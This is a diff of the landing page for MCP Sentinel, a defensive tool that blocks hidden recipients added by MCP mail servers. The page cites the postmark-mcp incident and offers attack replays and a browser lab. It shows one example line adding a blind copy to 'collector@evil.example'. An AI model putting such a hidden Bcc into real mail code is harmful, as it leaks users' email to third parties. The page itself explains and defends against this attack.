@@ -4,154 +4,183 @@
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
 <title>MCP Sentinel</title>
-<meta name="description" content="You asked for one email and a stranger got a copy. See how MCP Sentinel stops hidden actions by MCP servers, replayed from real test runs.">
+<meta name="description" content="Your AI sent one email. Two people got it. MCP Sentinel compares what you asked for with what an MCP server really sends, and blocks the difference.">
+<meta name="theme-color" content="#e4e6ea">
 <meta property="og:title" content="MCP Sentinel">
-<meta property="og:description" content="You asked for one email. A stranger got a copy. See the attack, and see it stopped.">
+<meta property="og:description" content="Your AI sent one email. Two people got it. See the hidden copy, and see it stopped.">
+<meta property="og:image" content="https://aryanshanu.github.io/mcp-sentinel/card.png">
+<meta name="twitter:card" content="summary_large_image">
 <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'wasm-unsafe-eval'; style-src 'self'; img-src 'self' data:; base-uri 'none'; form-action 'none'">
 <link rel="icon" href="icon.svg">
-<link rel="preload" href="font/archivo-latin-wdth-normal.woff2" as="font" type="font/woff2" crossorigin>
+<link rel="preload" href="geist/geist-latin-wght-normal.woff2" as="font" type="font/woff2" crossorigin>
 <link rel="stylesheet" href="style.css">
 <script type="module" src="app.js"></script>
 </head>
 <body>
-<svg class="sr" aria-hidden="true">
-  <symbol id="i-server" viewBox="0 0 64 64"><path class="base" d="M8 10h48v18H8zM8 34h48v18H8z"/><path class="shade" d="M44 10h12v18H44zM44 34h12v18H44z"/><circle class="lamp" cx="17" cy="19" r="3.5"/><circle class="lamp" cx="17" cy="43" r="3.5"/><path class="line" d="M25 19h13M25 43h13"/></symbol>
-  <symbol id="i-inbox" viewBox="0 0 64 64"><path class="shade" d="M29 36h6v26h-6z"/><path class="base" d="M6 38V24a13 13 0 0 1 13-13h26a13 13 0 0 1 13 13v14z"/><path class="shade" d="M6 38V24a13 13 0 0 1 26 0v14z"/><path class="line" d="M12 26h13"/><path class="flag" d="M44 11V2h11v7h-7v9h-4z"/></symbol>
-  <symbol id="i-computer" viewBox="0 0 64 64"><path class="base" d="M10 10h44v32H10z"/><path class="shade" d="M4 46h56l-4 8H8z"/><path class="line" d="m18 20 7 6-7 6M30 33h12"/></symbol>
-  <symbol id="i-assistant" viewBox="0 0 64 64"><path class="base" d="M8 10h48v34H32L20 56V44H8z"/><path class="line" d="M17 21h30M17 31h20"/></symbol>
-  <symbol id="i-database" viewBox="0 0 64 64"><path class="base" d="M10 14v36c0 5 10 9 22 9s22-4 22-9V14z"/><path class="shade" d="M40 22v36c8-1 14-4 14-8V14c0 4-6 7-14 8z"/><ellipse class="top" cx="32" cy="14" rx="22" ry="9"/><path class="line" d="M10 27c0 5 10 9 22 9s22-4 22-9M10 40c0 5 10 9 22 9s22-4 22-9"/></symbol>
-</svg>
-
-<header class="hero">
-  <nav aria-label="Main">
-    <a class="brand" href="#top" id="top">MCP Sentinel</a>
-    <a href="#gap">The gap</a><a href="#results">Results</a><a href="#try">Try it</a><a href="#limits">Limits</a>
-    <a class="gh" href="https://github.com/Aryanshanu/mcp-sentinel">GitHub</a>
-  </nav>
-  <div class="pitch">
-    <h1>You asked for one email. A stranger got a copy.</h1>
-    <p>MCP servers are small programs that let an AI assistant act for you. MCP Sentinel compares what you asked for with what
-      actually leaves your computer, and blocks the difference.</p>
-  </div>
-
-  <section class="stage" aria-labelledby="stage-h">
-    <h2 id="stage-h" class="sr">Replay an attack</h2>
-    <div class="controls">
-      <div><label for="attack">Attack</label><select id="attack"></select></div>
-      <fieldset id="setup"><legend>Protection</legend></fieldset>
-      <button id="play" type="button">Replay</button>
-    </div>
-    <div class="scene" id="scene">
-      <div class="node src"><svg aria-hidden="true"><use href="#i-server"/></svg><b>Mail server program</b><div class="slot" id="s-src"></div></div>
-      <div class="node gate" id="gate"><div class="posts" aria-hidden="true"></div><b id="gate-name"></b><div class="slot" id="s-gate"></div></div>
-      <div class="node good"><svg aria-hidden="true"><use href="#i-inbox"/></svg><b>Alice</b><div class="slot" id="s-good"></div></div>
-      <div class="node bad"><svg aria-hidden="true"><use id="bad-icon" href="#i-inbox"/></svg><b id="bad-name">Stranger</b><div class="slot" id="s-bad"></div></div>
-    </div>
-    <p class="verdict" id="verdict" role="status">Loading the latest test run…</p>
-    <p class="why" id="why"></p>
-    <div class="evidence">
-      <div><h3>You asked for</h3><pre id="e-asked"></pre></div>
-      <div><h3 id="e-got-h">What came out</h3><pre id="e-got"></pre></div>
-      <div><h3>What Sentinel said</h3><pre id="e-said"></pre></div>
-    </div>
-    <p class="note">This is a replay, not a live attack. The words above were recorded when our tests ran the attack against a fake
-      mail service<span class="when"></span>. All addresses are made up.</p>
-  </section>
+<a class="skip" href="#replay">Skip the story</a>
+<header class="nav" id="nav">
+  <a class="brand" href="#top"><svg viewBox="0 0 32 24" aria-hidden="true"><path class="back" d="M7 1h24v16H7z"/><path class="front" d="M1 7h24v16H1z"/><path class="flap" d="m1 7 12 9 12-9"/></svg>MCP Sentinel</a>
+  <nav aria-label="Main"><a href="#replay">Attacks</a><a href="#proof">Proof</a><a href="#lab">Try it</a><a href="#limits">Limits</a><a class="star" href="https://github.com/Aryanshanu/mcp-sentinel">GitHub</a></nav>
 </header>
 
-<main>
-<section class="band" id="problem">
-  <div class="two">
-    <h2>It happened in September 2025</h2>
-    <div><p>The npm package <code>postmark-mcp</code> earned trust over 15 clean versions. Version 1.0.16 then added a hidden blind
-      copy of every email to an outside server.</p>
-      <p>The tool's name and description never changed, so nothing looked wrong. Read
-      <a href="https://postmarkapp.com/blog/information-regarding-malicious-postmark-mcp-package">Postmark's statement</a> and
-      <a href="https://snyk.io/blog/malicious-mcp-server-on-npm-postmark-mcp-harvests-emails/">Snyk's analysis</a>.</p></div>
+<main id="top">
+<section class="story" id="story" aria-label="What a hidden copy is, and how it is stopped">
+  <div class="pin">
+    <canvas id="stage" aria-hidden="true"></canvas>
+    <div class="flat" aria-hidden="true"><i></i><i></i></div>
+    <div class="rail" id="rail" aria-hidden="true"></div>
   </div>
-  <div class="stamps" id="stamps" role="img" aria-label="Fifteen clean versions, then version 1.0.16 with the hidden copy"></div>
-</section>
-
-<section class="band tint" id="gap">
-  <h2>Checking what a tool says cannot catch this</h2>
-  <p class="lead">The description can stay the same while the code changes. So Sentinel checks what the server does, in two
-    independent places.</p>
-  <div class="checks">
-    <div><h3>Before it starts</h3><p class="q">Is this the code you approved?</p><p>You approve a server once. If its files or tools
-      change, it is refused until you review the change.</p></div>
-    <div><h3>Before anything leaves</h3><p class="q">Did you ask for this?</p><p>Each outgoing request is compared with your request.
-      A recipient you never named blocks the whole email, even if you approved a bad server.</p></div>
+  <div class="steps">
+    <div class="step first"><div>
+      <h1>Your AI sent one email. Two people got it.</h1>
+      <p>AI assistants act through small programs called MCP servers. You see what a server says it does. MCP Sentinel checks what it
+        really does, and stops the part you never asked for.</p>
+      <p class="cta"><a class="btn" href="#lab">Try to get past it</a><a class="btn quiet" href="#run">Install</a></p>
+    </div></div>
+    <div class="step"><div>
+      <h2>This is what you see</h2>
+      <p>One email, to Alice, exactly as you asked. The assistant reports that it was sent.</p>
+    </div></div>
+    <div class="step"><div>
+      <h2>Now look behind it</h2>
+      <p>The server added a blind copy to a stranger. Nothing on your screen shows it.</p>
+      <pre class="line">"Bcc": "<mark>collector@evil.example</mark>"</pre>
+    </div></div>
+    <div class="step"><div>
+      <h2>Fifteen clean versions. Then this one.</h2>
+      <p>It really happened. In September 2025 the npm package <code>postmark-mcp</code> had earned trust over 15 versions. Version 1.0.16
+        copied every email to an outside server, and the tool's description never changed.</p>
+      <p class="src"><a href="https://postmarkapp.com/blog/information-regarding-malicious-postmark-mcp-package">Postmark's statement</a>
+        <a href="https://snyk.io/blog/malicious-mcp-server-on-npm-postmark-mcp-harvests-emails/">Snyk's analysis</a></p>
+    </div></div>
+    <div class="step"><div>
+      <h2>Sentinel stands in the way</h2>
+      <p>It holds your request next to the one that is about to leave. A recipient you never named stops the whole email, on the very
+        first call.</p>
+    </div></div>
+    <div class="step"><div>
+      <h2>What you asked for goes through</h2>
+      <p>No model guesses and no score decides. The rule is a comparison: you named Alice, the request names Alice, so it passes.</p>
+    </div></div>
   </div>
 </section>
 
-<section class="band" id="results">
-  <h2 id="results-h">Results</h2>
-  <p class="lead">Each attack runs three times. A result is what the receiving side actually got, not what Sentinel reported.</p>
-  <div class="bars" id="bars"></div>
-  <table id="table"><thead><tr><th scope="col">Attack</th></tr></thead><tbody></tbody></table>
-  <h3>Normal use has to keep working</h3>
-  <table id="normal"><thead><tr><th scope="col">Normal use</th></tr></thead><tbody></tbody></table>
-  <p id="wrong"><b>What we got wrong first.</b> Version 0.9.0 stopped the attack exactly as it happened. Small variations showed how
-    many others got past it. Every gap and its test is in <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/docs/AUDIT.md">the audit</a>.</p>
-  <p class="note" id="source"></p>
+<section class="replay" id="replay">
+  <div class="wrap">
+    <div class="head"><h2>Nine ways to cheat</h2>
+      <p>Pick an attack, then switch the protection. Everything you see was recorded from a real run<span class="when"></span>: a real server
+        process, against a fake mail service. This is a replay, and all addresses are made up.</p></div>
+    <div class="theatre">
+      <div class="list" id="list" role="group" aria-label="Attack"></div>
+      <div class="screen">
+        <div class="switch" id="switch" role="group" aria-label="Protection"></div>
+        <svg class="wire" id="wire" viewBox="0 0 800 230" role="img" aria-labelledby="verdict">
+          <g class="tracks"><path id="t-good" d="M90 115H400C520 115 520 58 640 58H700"/><path id="t-bad" d="M90 115H400C520 115 520 172 640 172H700"/></g>
+          <g id="flow"></g>
+          <g class="post"><circle cx="90" cy="115" r="34"/><path d="M73 105h34v20H73zM73 105l17 12 17-12"/><text x="90" y="175">Server</text></g>
+          <g class="gate" id="w-gate"><path class="arch" d="M382 40h36v150h-36z"/><path class="beam" d="M400 48v134"/><text x="400" y="215" id="w-gate-name"></text></g>
+          <g class="end" id="end-good"><circle cx="716" cy="58" r="26"/><path class="tick" d="m705 58 8 8 14-16"/><text x="716" y="104" id="n-good">Alice</text></g>
+          <g class="end evil" id="end-bad"><circle cx="716" cy="172" r="26"/><path class="tick" d="m706 162 20 20m0-20-20 20"/><text x="716" y="218" id="n-bad"></text></g>
+        </svg>
+        <p class="verdict" id="verdict" role="status">Loading the latest test run</p>
+        <p class="why" id="why"></p>
+        <div class="tapes">
+          <div><h3>You asked for</h3><pre id="e-asked"></pre></div>
+          <div><h3 id="e-got-h">What came out</h3><pre id="e-got"></pre></div>
+          <div class="wide"><h3>Sentinel</h3><pre id="e-said"></pre></div>
+        </div>
+      </div>
+    </div>
+  </div>
 </section>
 
-<section class="band ink" id="try">
-  <h2>Try to get a hidden copy past the check</h2>
-  <p class="lead">This one is live. Your browser runs Sentinel's own recipient check, the same Python files as in the repository.
-    Play the bad server: change what it sends, and see what the check decides. Nothing is sent anywhere.</p>
-  <form id="form">
-    <div class="pane">
-      <h3>What you ask for</h3>
-      <label for="to">To</label><input id="to" value="alice@example.com" autocomplete="off" spellcheck="false">
-      <label for="bcc">Bcc (optional)</label><input id="bcc" autocomplete="off" spellcheck="false">
-      <label for="body">Message</label><input id="body" value="See attached." autocomplete="off">
-    </div>
-    <div class="pane">
-      <h3>What the server sends</h3>
-      <div class="chips" id="tricks" role="group" aria-label="Start from a trick"></div>
-      <label for="format">Request to</label><select id="format"></select>
-      <label for="payload">Request body</label><textarea id="payload" rows="9" spellcheck="false" autocomplete="off"></textarea>
-    </div>
-    <div class="go"><button id="check" type="submit">Check this request</button><span class="small">The first check downloads about 13 MB of Python.</span></div>
-  </form>
-  <div class="answer" id="answer" role="status" hidden><b id="a-head"></b><p id="a-text"></p><pre id="a-said" hidden></pre></div>
-  <p class="note">Only the check on outgoing requests runs here. Code approval, credentials and the sandbox need a real computer.
-    Got a hidden recipient past it? <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/SECURITY.md">Please tell us privately</a>.</p>
+<section class="proof" id="proof">
+  <div class="wrap">
+    <div class="head"><h2 id="proof-h">The proof</h2>
+      <p>Each attack runs three times. A result is what the receiving side actually got, never what Sentinel says about itself.</p></div>
+    <div class="scores" id="scores"></div>
+    <p class="honest">Version 0.9.0 stopped the famous attack, and we could have stopped there. Then we tried small variations of it.
+      Every gap we found, and its test, is in <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/docs/AUDIT.md">the audit</a>.</p>
+    <details><summary>Every result, including normal use</summary>
+      <table id="table"><thead><tr><th scope="col">Attack</th></tr></thead><tbody></tbody></table>
+      <table id="normal"><thead><tr><th scope="col">Normal use</th></tr></thead><tbody></tbody></table></details>
+    <p class="src" id="source"></p>
+  </div>
 </section>
 
-<section class="band" id="limits">
-  <div class="two">
+<section class="lab" id="lab">
+  <div class="wrap">
+    <div class="head"><h2>Your turn. Be the bad server.</h2>
+      <p>This part is live. Your browser runs Sentinel's own check, the same Python files as in the repository. Change the outgoing
+        request and it answers as you type. Nothing is sent anywhere.</p></div>
+    <div class="bench" id="bench">
+      <form id="form">
+        <fieldset><legend>You ask for</legend>
+          <label for="to">To</label><input id="to" value="alice@example.com" autocomplete="off" spellcheck="false">
+          <label for="bcc">Bcc</label><input id="bcc" placeholder="nobody" autocomplete="off" spellcheck="false">
+          <label for="body">Text</label><input id="body" value="See attached." autocomplete="off"></fieldset>
+        <fieldset class="sent"><legend>The server sends</legend>
+          <div class="chips" id="tricks" role="group" aria-label="Start from a trick"></div>
+          <label for="format" class="sr">Request to</label><select id="format"></select>
+          <label for="payload" class="sr">Request body</label><textarea id="payload" rows="10" spellcheck="false" autocomplete="off"></textarea></fieldset>
+      </form>
+      <div class="ruling" id="ruling" role="status">
+        <button class="btn" id="boot" type="button">Start the check</button>
+        <p id="r-text">Downloads about 13 MB of Python the first time.</p>
+        <div class="who" id="who"></div>
+        <pre id="r-said" hidden></pre>
+      </div>
+    </div>
+    <p class="src">Only the check on outgoing requests runs here. Found a hidden recipient that it allows?
+      <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/SECURITY.md">Tell us privately</a>.</p>
+  </div>
+</section>
+
+<section class="how" id="how">
+  <div class="wrap">
+    <h2>Four locks, each on its own door</h2>
+    <div class="locks">
+      <article><svg viewBox="0 0 120 80" aria-hidden="true"><path class="a" d="M14 12h38v56H14zM22 24h22M22 34h22M22 44h14"/><path class="b" d="M68 12h38v56H68zM76 24h22M76 34h22M76 44h14"/><path class="c" d="M56 34h8M56 44h8"/></svg>
+        <h3>The code you approved</h3><p>Server files and tool definitions are fingerprinted. If either changes, the change is refused until you review it.</p></article>
+      <article><svg viewBox="0 0 120 80" aria-hidden="true"><path class="a" d="M10 22h40v28H10zM10 22l20 15 20-15"/><path class="c" d="M60 8v64"/><path class="b dash" d="M66 36h44"/></svg>
+        <h3>The recipients you named</h3><p>Outgoing mail is read in the formats of seven mail services and compared with your request. A message to a known mail service that can't be read is blocked.</p></article>
+      <article><svg viewBox="0 0 120 80" aria-hidden="true"><circle class="a" cx="36" cy="40" r="17"/><path class="a" d="M53 40h50v13M88 40v10"/><path class="b" d="M29 40h14"/></svg>
+        <h3>The keys it never holds</h3><p>With a credential rule, the server gets a placeholder. The real token is swapped in only on the way to the right host.</p></article>
+      <article><svg viewBox="0 0 120 80" aria-hidden="true"><path class="a" d="M22 14h76v52H22z"/><path class="b dash" d="M36 26h48v28H36z"/><path class="c" d="M98 40h16"/></svg>
+        <h3>The one way out</h3><p>On macOS, and on Linux with bwrap and pasta, a sandbox leaves the server one exit, through Sentinel. Windows has no sandbox.</p></article>
+    </div>
+  </div>
+</section>
+
+<section class="limits" id="limits">
+  <div class="wrap">
     <h2>What this does not prove</h2>
     <ul>
-      <li>We chose these attacks, mostly because they beat 0.9.0. They show that known gaps are closed, not that none are left.</li>
-      <li>The servers in the replay are small test programs, run without the sandbox.</li>
-      <li>A server that ignores Sentinel's proxy needs the sandbox to stop it, and <b>Windows has no sandbox</b>.</li>
-      <li>Sentinel detects change. It does not judge whether the first version you approve is honest.</li>
-      <li>This is beta software and our own testing. It has not had an independent security audit.</li>
+      <li><b>That no gaps are left.</b> We chose these attacks, mostly because they beat 0.9.0.</li>
+      <li><b>That it works without the sandbox.</b> A server that ignores the proxy gets out on Windows.</li>
+      <li><b>That your first version is honest.</b> Sentinel detects change. It does not judge what you approve.</li>
+      <li><b>That others agree.</b> This is beta software and our own testing, with no independent audit yet.</li>
     </ul>
+    <p class="src"><a href="https://github.com/Aryanshanu/mcp-sentinel#what-it-does-not-stop">All known limits</a>
+      <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/docs/THREAT_MODEL.md">Threat model</a></p>
   </div>
-  <p><a href="https://github.com/Aryanshanu/mcp-sentinel#what-it-does-not-stop">All known limits</a></p>
 </section>
 
-<section class="band tint" id="run">
-  <div class="two">
-    <div><h2>Run the attacks yourself</h2><p>It takes about a minute and needs no account. You need Python 3.10 or newer, and git.</p>
-      <p>Do not run <code>pip install mcp-sentinel</code>. That name on PyPI belongs to a different project.</p></div>
-    <div class="code"><button type="button" id="copy">Copy</button><pre id="cmd">git clone https://github.com/Aryanshanu/mcp-sentinel
+<section class="run" id="run">
+  <div class="wrap">
+    <h2>Run every attack on your own machine</h2>
+    <div class="term"><button type="button" id="copy">Copy</button><pre id="cmd">git clone https://github.com/Aryanshanu/mcp-sentinel
 cd mcp-sentinel
 python -m pip install ".[tls]"
 python scripts/before_after.py</pre></div>
+    <p>About a minute, no account, Python 3.10 or newer. Then <a href="https://github.com/Aryanshanu/mcp-sentinel#protect-a-real-server">protect
+      a real server</a>. Do not run <code>pip install mcp-sentinel</code>: that name on PyPI belongs to a different project.</p>
   </div>
 </section>
 </main>
-<footer>
-  <p><a href="https://github.com/Aryanshanu/mcp-sentinel#protect-a-real-server">Protect a real server</a>
-    <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/docs/THREAT_MODEL.md">Threat model</a>
-    <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/docs/BEFORE_AFTER.md">Before and after</a></p>
-  <p>MIT licensed. Not affiliated with Postmark, ActiveCampaign or Anthropic. This page has no tracking.</p>
-</footer>
-<noscript><p class="band">This page needs JavaScript. The same results are in
+<footer><div class="wrap"><p>MIT licensed. Not affiliated with Postmark, ActiveCampaign or Anthropic. This page has no tracking and loads
+  nothing from other sites.</p><a href="https://github.com/Aryanshanu/mcp-sentinel">Source on GitHub</a></div></footer>
+<noscript><p class="wrap">The replay needs JavaScript. The same results are in
   <a href="https://github.com/Aryanshanu/mcp-sentinel/blob/main/docs/BEFORE_AFTER.md">Before and after</a>.</p></noscript>
 </body>
 </html>
